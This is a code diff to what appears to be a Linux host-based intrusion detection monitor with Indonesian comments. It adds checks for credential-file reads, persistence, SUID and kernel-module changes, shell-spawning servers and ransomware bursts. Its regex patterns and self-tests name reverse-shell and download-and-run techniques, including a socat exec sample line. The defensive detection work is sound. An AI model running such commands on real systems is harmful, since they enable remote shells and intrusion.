@@ -29,6 +29,9 @@ import translations
 _IPV4 = r"\d{1,3}(?:\.\d{1,3}){3}"
 _EXE = re.compile(r'exe="([^"]+)"')
 
+# Berkas kredensial yang dibaca = indikasi credential access (auditd -p r).
+_CRED_PATHS = ("/etc/shadow", "/etc/gshadow", "/etc/sudoers")
+
 
 # ========== Helper parse ==========
 def _host(peer):
@@ -68,6 +71,9 @@ def _persist_audit_rules(paths):
             f.write(_EXEC_RULES)
             for p in paths:
                 f.write(f"-w {p} -p wa -k nw_watch\n")
+            for p in _CRED_PATHS:
+                if os.path.exists(p):
+                    f.write(f"-w {p} -p r -k nw_cred\n")
     except OSError as e:
         db.log_action("scheduler", "audit_rules", _RULES_FILE, f"gagal tulis: {e}")
         return
@@ -302,23 +308,32 @@ def check_execve_suspicious(events=None):
 _last_fim = 0.0
 
 
-def check_file_integrity():
-    """Bandingkan hash file vs baseline pada interval FIM -> alert bila berubah."""
+def check_file_integrity(changes=None):
+    """Bandingkan hash file vs baseline pada interval FIM -> alert bila berubah.
+
+    `changes` bisa di-inject (uji/unit); bila None ambil dari FIM sungguhan.
+    Perubahan massal dalam satu pass = indikasi ransomware (rule terpisah).
+    """
     global _last_fim
-    now = time.monotonic()
-    if now - _last_fim < db.setting_int("fim_interval", db.FIM_INTERVAL):
+    if changes is None:
+        now = time.monotonic()
+        if now - _last_fim < db.setting_int("fim_interval", db.FIM_INTERVAL):
+            return
+        _last_fim = now
+        paths = [p.strip() for p in db.setting("fim_paths", db.FIM_PATHS).split(",") if p.strip()]
+        if not paths:
+            return
+        changes = db.fim_check(paths)
+        allow = rules.load_allowlist()
+        changes = [c for c in changes if not any(rx.search(c[1]) for rx in allow["paths"])]
+    if not changes:
         return
-    _last_fim = now
-    paths = [p.strip() for p in db.setting("fim_paths", db.FIM_PATHS).split(",") if p.strip()]
-    if not paths:
-        return
-    changes = db.fim_check(paths)
-    allow = rules.load_allowlist()
-    changes = [c for c in changes if not any(rx.search(c[1]) for rx in allow["paths"])]
-    if changes:
-        detail = "; ".join(f"{c}:{p}" for c, p, _ in changes[:8])
-        db.add_alert("high", "file_integrity",
-                     translations.fmt("alert_fim", n=len(changes)), detail)
+    detail = "; ".join(f"{c}:{p}" for c, p, _ in changes[:8])
+    db.add_alert("high", "file_integrity",
+                 translations.fmt("alert_fim", n=len(changes)), detail)
+    if len(changes) >= db.RANSOM_THRESHOLD:
+        db.add_alert("high", "ransomware_burst",
+                     translations.fmt("alert_ransomware", n=len(changes)), detail)
 
 
 def check_portscan():
@@ -450,7 +465,12 @@ _CMD_PATTERNS = [
     (re.compile(r"(?i)\|\s*(?:ba|da|z|k)?sh\b"), "pipe ke shell", "high"),
     (re.compile(r"(?i)\b(?:base64|xxd)\b[^|]*\|\s*(?:ba|z)?sh"), "decode lalu eksekusi", "high"),
     (re.compile(r"(?i)\bnc(?:at)?\b[^\n]*\s-e\b"), "netcat -e (reverse shell)", "high"),
+    (re.compile(r"(?i)\bsocat\b[^\n]*\b(?:exec|system):"), "socat exec (reverse shell)", "high"),
     (re.compile(r"(?i)\b(?:curl|wget)\b[^\n]*\|\s*(?:ba|z)?sh"), "download lalu eksekusi", "high"),
+    (re.compile(r"(?i)\bawk\b[^\n]*\bsystem\s*\("), "awk system()", "medium"),
+    (re.compile(r"(?i)\bopenssl\b[^\n]*s_client\b[^\n]*-connect"), "openssl s_client", "medium"),
+    (re.compile(r"(?i)\bhistory\s+-c\b|>\s*~?/\.(?:bash|zsh)_history\b"),
+     "hapus jejak history", "medium"),
     (re.compile(r"(?i)\b(?:curl|wget)\b[^\n]*\s(?:-o|--output|-O)\s*\S*(?:/tmp|/dev/shm|/var/tmp|/run)/"),
      "download ke dir temporer", "medium"),
     (re.compile(r"(?i)\bchmod\s+[0-7]*x[0-7]*\b[^\n]*/tmp/"), "chmod +x di /tmp", "medium"),
@@ -539,6 +559,226 @@ def check_ioc_connection():
                          translations.fmt("alert_ioc_conn", ip=h, proc=c.get("proc") or "?"),
                          f"{c.get('proc')} -> {c['peer']}")
             return
+
+
+# ========== P1: deteksi behavioral ==========
+def _cred_watch_paths():
+    """Path kredensial yang ada di sistem (shadow/sudoers + private key SSH)."""
+    paths = [p for p in _CRED_PATHS if os.path.exists(p)]
+    for h in lc._homes():
+        for key in ("id_rsa", "id_ed25519", "id_ecdsa", "id_dsa"):
+            p = os.path.join(h, ".ssh", key)
+            if os.path.isfile(p):
+                paths.append(p)
+    return paths
+
+
+def check_credential_access(lines=None):
+    """Baca berkas kredensial (auditd watch read `-p r`, key `nw_cred`).
+
+    Delta jumlah event vs pemeriksaan sebelumnya -> alert `credential_access`.
+    `lines` bisa di-inject untuk uji tanpa auditd.
+    """
+    if lines is None:
+        if not _audit_available():
+            return
+        row = db._execute("SELECT value FROM meta WHERE key='cred_watchers'")
+        done = set(json.loads(row[0][0])) if row else set()
+        for p in _cred_watch_paths():
+            if p in done:
+                continue
+            if not lc.run(["auditctl", "-w", p, "-p", "r", "-k", "nw_cred"], use_sudo=True):
+                done.add(p)
+        db._execute("INSERT OR REPLACE INTO meta(key,value) VALUES('cred_watchers',?)",
+                    (json.dumps(sorted(done)),))
+        if not done:
+            return
+        lines = lc.run(["ausearch", "-k", "nw_cred", "-ts", "today"], use_sudo=True)
+    count = len(lines)
+    base = db._execute("SELECT value FROM meta WHERE key='cred_count'")
+    prev = int(base[0][0]) if base else None
+    db._execute("INSERT OR REPLACE INTO meta(key,value) VALUES('cred_count',?)", (str(count),))
+    if prev is None or count <= prev:
+        return
+    allow = rules.load_allowlist()["procs"]
+    exes = [e for e in sorted({m.group(1) for line in lines[-20:]
+                                for m in [_EXE.search(line)] if m})
+            if os.path.basename(e) not in allow]
+    db.add_alert("high", "credential_access",
+                 translations.fmt("alert_cred", n=count - prev,
+                                  paths=", ".join(_CRED_PATHS)),
+                 "exe: " + ", ".join(exes or ["?"]))
+
+
+_PERSIST_DIRS = {
+    "systemd": ("/etc/systemd/system", "/etc/systemd/user"),
+    "cron": ("/etc/cron.d", "/var/spool/cron/crontabs",
+             "/etc/cron.hourly", "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly"),
+    "profile.d": ("/etc/profile.d",),
+}
+
+
+def _passwd_users():
+    users = set()
+    try:
+        with open("/etc/passwd") as f:
+            for line in f:
+                name = line.split(":", 1)[0].strip()
+                if name:
+                    users.add(name)
+    except OSError:
+        pass
+    return users
+
+
+def _persistence_inventory():
+    """Inventaris titik autostart: systemd/cron/sudoers/authorized_keys/user/ld.preload."""
+    inv = {}
+    for kind, dirs in _PERSIST_DIRS.items():
+        items = set()
+        for d in dirs:
+            try:
+                items.update(os.path.join(d, n) for n in os.listdir(d) if not n.startswith("."))
+            except OSError:
+                pass
+        inv[kind] = items
+    inv["sudoers"] = {os.path.join("/etc/sudoers.d", n) for n in
+                      (os.listdir("/etc/sudoers.d") if os.path.isdir("/etc/sudoers.d") else [])}
+    inv["users"] = _passwd_users()
+    inv["authorized_keys"] = {p for p in (os.path.join(h, ".ssh", "authorized_keys")
+                                          for h in lc._homes()) if os.path.isfile(p)}
+    inv["preload"] = {"/etc/ld.so.preload"} if os.path.exists("/etc/ld.so.preload") else set()
+    return inv
+
+
+def check_persistence(inventory=None):
+    """Deteksi titik autostart baru (T1543/T1053/T1098) vs baseline.
+
+    Run pertama hanya menyimpan baseline (senyap). `inventory` bisa di-inject.
+    """
+    inv = inventory if inventory is not None else _persistence_inventory()
+    row = db._execute("SELECT value FROM meta WHERE key='persist_inv'")
+    prev = json.loads(row[0][0]) if row else None
+    db._execute("INSERT OR REPLACE INTO meta(key,value) VALUES('persist_inv',?)",
+                (json.dumps({k: sorted(v) for k, v in inv.items()}),))
+    if prev is None:
+        return
+    added = [f"{kind}:{item}"
+             for kind, cur in inv.items()
+             for item in sorted(set(cur) - set(prev.get(kind, [])))]
+    if added:
+        db.add_alert("high", "persistence",
+                     translations.fmt("alert_persist", n=len(added)),
+                     "; ".join(added[:8]))
+
+
+_SUID_DIRS = ("/usr/bin", "/usr/sbin", "/bin", "/sbin", "/usr/local/bin",
+              "/usr/local/sbin", "/tmp", "/var/tmp", "/dev/shm")
+_last_rootcheck = 0.0
+_ROOTCHECK_INTERVAL = 300          # detik antar pemindaian integritas host
+
+
+def _suid_set(dirs=None):
+    """Himpunan 'path:mode' file ber-bit SUID/SGID pada dir penting."""
+    out = set()
+    for d in (dirs if dirs is not None else _SUID_DIRS):
+        try:
+            for dp, _, files in os.walk(d):
+                for n in files:
+                    p = os.path.join(dp, n)
+                    try:
+                        mode = os.lstat(p).st_mode
+                    except OSError:
+                        continue
+                    if mode & (stat.S_ISUID | stat.S_ISGID):
+                        out.add(f"{p}:{oct(mode & 0o7777)}")
+        except OSError:
+            pass
+    return out
+
+
+def _promisc_ifaces():
+    """Interface jaringan ber-flag IFF_PROMISC (indikasi sniffing)."""
+    out = []
+    base = "/sys/class/net"
+    try:
+        for i in os.listdir(base):
+            try:
+                with open(os.path.join(base, i, "flags")) as f:
+                    flags = int(f.read().strip(), 16)
+            except (OSError, ValueError):
+                continue
+            if flags & 0x100:
+                out.append(i)
+    except OSError:
+        pass
+    return out
+
+
+def _kernel_modules():
+    return [l.split()[0] for l in lc.run(["lsmod"]) if l and not l.startswith("Module")]
+
+
+def check_rootcheck(suid=None, modules=None, promisc=None):
+    """Integritas host ala rootcheck: SUID/SGID baru, modul kernel baru, NIC promisc.
+
+    Baseline disimpan saat run pertama (senyap). Parameter bisa di-inject utk uji.
+    """
+    global _last_rootcheck
+    live = suid is None and modules is None and promisc is None
+    if live:                                # walk SUID dir berat -> batasi interval
+        now = time.monotonic()
+        if now - _last_rootcheck < _ROOTCHECK_INTERVAL:
+            return
+        _last_rootcheck = now
+    suid = _suid_set() if suid is None else set(suid)
+    modules = set(_kernel_modules() if modules is None else modules)
+    promisc = _promisc_ifaces() if promisc is None else list(promisc)
+    for key, cur, rule, sev, label in (
+            ("suid_base", suid, "suid_change", "high", "alert_suid"),
+            ("mod_base", modules, "kernel_module", "medium", "alert_module")):
+        row = db._execute("SELECT value FROM meta WHERE key=?", (key,))
+        prev = set(json.loads(row[0][0])) if row else None
+        db._execute("INSERT OR REPLACE INTO meta(key,value) VALUES(?,?)",
+                    (key, json.dumps(sorted(cur))))
+        if prev is not None and cur - prev:
+            db.add_alert(sev, rule, translations.fmt(label, n=len(cur - prev)),
+                         "; ".join(sorted(cur - prev)[:8]))
+    if promisc:
+        db.add_alert("high", "promisc_nic",
+                     translations.fmt("alert_promisc", ifaces=", ".join(sorted(promisc))),
+                     "IFF_PROMISC aktif")
+
+
+# Server/app yang normal tak men-spawn shell; kalau melakukannya = sangat mencurigakan.
+_SPAWN = re.compile(r"^(sh|bash|dash|zsh|ksh|nc|ncat|socat|python\d?|perl|ruby|php\d?|curl|wget)$")
+_SERVER_PARENTS = {"nginx", "apache2", "httpd", "php-fpm", "php7-fpm", "php8-fpm",
+                   "uwsgi", "gunicorn", "java", "tomcat", "catalina", "node",
+                   "mysqld", "mariadbd", "postgres", "redis-server", "mongod",
+                   "dockerd", "containerd-shim", "exim4", "postfix", "dovecot"}
+
+
+def check_anomaly(events=None):
+    """Parent-child tak lazim: web/db/mail server men-spawn shell/net-tool (T1059)."""
+    if events is None:
+        events = db.recent_exec_events(15)
+    comm_by_pid = {e["pid"]: e.get("comm") for e in events if e.get("pid")}
+    allow = rules.load_allowlist()["procs"]
+    hits = []
+    for e in events:
+        child = e.get("comm") or ""
+        parent = comm_by_pid.get(e.get("ppid")) or ""
+        if child in allow:
+            continue
+        if parent in _SERVER_PARENTS and _SPAWN.match(child):
+            hits.append(f"{parent}({e.get('ppid')})->{child}({e.get('pid')}): "
+                        f"{(e.get('argv') or '')[:100]}")
+    if hits:
+        db.add_alert("high", "suspicious_parent",
+                     translations.fmt("alert_parent", n=len(hits)),
+                     "; ".join(hits[:5]))
+
+
 
 
 # ========== Respons aktif ==========
@@ -831,6 +1071,10 @@ def tick():
     check_suspicious_command()
     check_suspicious_url()
     check_ioc_connection()
+    check_credential_access()
+    check_persistence()
+    check_rootcheck()
+    check_anomaly()
     react_new_alerts()
     notify_new_alerts()
 
@@ -952,3 +1196,57 @@ if __name__ == "__main__":
     assert unisolate() == "ok"
     assert ("-D", "INPUT", "-j", "NW_ISO") in ipt_calls
     print("[ok] monitor.py isolation valid")
+
+    # P1: LOLBin — pola baru (socat exec, awk system) harus kena
+    assert any(rx.search("socat tcp:203.0.113.9:1 exec:/bin/sh") for rx, _, _ in _CMD_PATTERNS)
+    assert any(rx.search("awk 'BEGIN{system(\"id\")}'") for rx, _, _ in _CMD_PATTERNS)
+    print("[ok] monitor.py LOLBin patterns valid")
+
+    # P1: persistence — baseline senyap, lalu titik autostart baru memicu alert
+    for k in ("persist_inv", "suid_base", "mod_base", "cred_count"):
+        db._execute("DELETE FROM meta WHERE key=?", (k,))
+    db._execute("DELETE FROM alerts")
+    check_persistence({"systemd": {"/etc/systemd/system/sshd.service"},
+                       "cron": set(), "users": {"root"}})
+    assert db._execute("SELECT COUNT(*) FROM alerts")[0][0] == 0, "baseline harus senyap"
+    check_persistence({"systemd": {"/etc/systemd/system/sshd.service",
+                                   "/etc/systemd/system/backdoor.service"},
+                       "cron": set(), "users": {"root", "evil"}})
+    assert "persistence" in {r[0] for r in db._execute("SELECT rule FROM alerts")}
+    print("[ok] monitor.py persistence (baseline + delta) valid")
+
+    # P1: rootcheck — SUID baru, modul kernel baru, NIC promisc
+    db._execute("DELETE FROM alerts")
+    check_rootcheck(suid={"/usr/bin/sudo:0o4755"}, modules={"ext4"}, promisc=[])
+    assert db._execute("SELECT COUNT(*) FROM alerts")[0][0] == 0, "baseline rootcheck senyap"
+    check_rootcheck(suid={"/usr/bin/sudo:0o4755", "/tmp/x:0o4755"},
+                    modules={"ext4", "rootkit"}, promisc=["eth0"])
+    hit = {r[0] for r in db._execute("SELECT rule FROM alerts")}
+    assert {"suid_change", "kernel_module", "promisc_nic"} <= hit, hit
+    print("[ok] monitor.py rootcheck (suid/module/promisc) valid")
+
+    # P1: credential access — delta event baca berkas kredensial
+    db._execute("DELETE FROM alerts")
+    check_credential_access(lines=[])
+    assert db._execute("SELECT COUNT(*) FROM alerts")[0][0] == 0, "baseline cred senyap"
+    check_credential_access(lines=['type=SYSCALL msg=audit(1.1:9): exe="/usr/bin/cat" key="nw_cred"',
+                                   'type=SYSCALL msg=audit(1.1:10): exe="/usr/bin/cat" key="nw_cred"'])
+    assert {r[0] for r in db._execute("SELECT rule FROM alerts")} == {"credential_access"}
+    print("[ok] monitor.py credential_access (delta) valid")
+
+    # P1: anomaly — web server men-spawn shell
+    db._execute("DELETE FROM alerts")
+    check_anomaly(events=[
+        {"pid": 10, "ppid": 1, "comm": "nginx", "exe": "/usr/sbin/nginx", "argv": "nginx"},
+        {"pid": 11, "ppid": 10, "comm": "bash", "exe": "/bin/bash", "argv": "bash -i"},
+    ])
+    assert "suspicious_parent" in {r[0] for r in db._execute("SELECT rule FROM alerts")}
+    print("[ok] monitor.py anomaly (parent-child) valid")
+
+    # P1: ransomware — perubahan file massal dalam satu pass FIM
+    db._execute("DELETE FROM alerts")
+    db.RANSOM_THRESHOLD = 3
+    check_file_integrity(changes=[("modified", f"/etc/f{i}", "a" * 64) for i in range(5)])
+    hit = {r[0] for r in db._execute("SELECT rule FROM alerts")}
+    assert {"file_integrity", "ransomware_burst"} <= hit, hit
+    print("[ok] monitor.py ransomware burst valid")
